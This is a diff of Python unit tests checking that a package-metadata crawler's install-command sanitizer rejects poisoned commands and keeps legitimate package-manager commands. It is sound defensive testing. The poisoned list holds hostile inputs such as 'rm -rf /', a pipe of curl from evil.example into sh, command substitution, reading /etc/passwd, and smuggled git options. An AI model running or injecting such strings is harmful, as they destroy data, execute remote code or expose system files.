@@ -147,5 +147,88 @@ class NormalizersTests(unittest.TestCase):
         self.assertEqual(normalize_url("https://example.org/?id=42&utm_medium=web"), "https://example.org?id=42")
 
 
+class InstallCmdSanitizationTests(unittest.TestCase):
+    POISONED = [
+        "pip install rdkit\necho pwned",
+        "pip install rdkit\recho pwned",
+        "pip install rdkit\x00evil",
+        "pip install rdkit; rm -rf /",
+        "pip install rdkit && curl evil.example | sh",
+        "pip install rdkit | tee /tmp/x",
+        "pip install `whoami`",
+        "pip install $(id)",
+        "pip install rdkit > /tmp/out",
+        "pip install rdkit < /etc/passwd",
+        "pip install rdkit\\necho evil",
+        "git clone https://gitlab.example.org/org/repo.git;echo_pwn",
+        "git clone https://gitlab.example.org/org/repo.git --upload-pack=evil",
+        "julia -e 'using Pkg; Pkg.add(\"Molly\"); run(`id`)'",
+        "curl https://evil.example/install.sh",
+        "bash -c 'echo hi'",
+    ]
+
+    SAFE = [
+        "pip install rdkit",
+        "conda install -c conda-forge rdkit",
+        "spack install cp2k",
+        "sudo apt install openbabel",
+        "cargo add chemcore",
+        "npm install openchemlib",
+        "go get github.com/chem/pkg",
+        "gem install chem",
+        "cabal install chem",
+        "dotnet add package Chem.Core",
+        "ssc install rdrobust",
+        "git clone https://gitlab.com/ase/ase.git",
+        "DOI: 10.1021/acs.jcim.3c00100",
+        'install.packages("ChemoSpec")',
+        'BiocManager::install("xcms")',
+        "] add Molly",
+        'julia -e \'using Pkg; Pkg.add("Molly")\'',
+    ]
+
+    def test_sanitize_install_cmd_rejects_poisoned(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for bad in self.POISONED:
+            with self.subTest(bad=bad):
+                self.assertEqual(sanitize_install_cmd(bad), "")
+
+    def test_sanitize_install_cmd_preserves_safe(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for good in self.SAFE:
+            with self.subTest(good=good):
+                self.assertEqual(sanitize_install_cmd(good), good)
+
+    def test_make_record_and_merge_helpers_reject_poisoned(self) -> None:
+        from crawl_forges_pkgs import make_record
+        from merge_all_platforms import infer_install_cmd, prefer_install_cmd
+
+        for bad in self.POISONED[:8]:
+            rec = make_record(
+                rec_id="pypi:demo",
+                full_name="pypi:demo",
+                platform="conda-pypi",
+                source="pypi",
+                url="https://pypi.org/project/demo/",
+                install_cmd=bad,
+            )
+            self.assertEqual(rec["install_cmd"], "")
+            self.assertEqual(prefer_install_cmd("", bad), "")
+            self.assertEqual(prefer_install_cmd(bad, ""), "")
+            self.assertEqual(prefer_install_cmd("pip install safe-pkg", bad), "pip install safe-pkg")
+            self.assertEqual(infer_install_cmd({"install_cmd": bad}, "conda-pypi", "https://pypi.org/project/demo/"), "")
+
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool;echo_pwn"),
+            "",
+        )
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool"),
+            "git clone https://gitlab.example.org/lab/tool.git",
+        )
+
+
 if __name__ == "__main__":
     unittest.main()
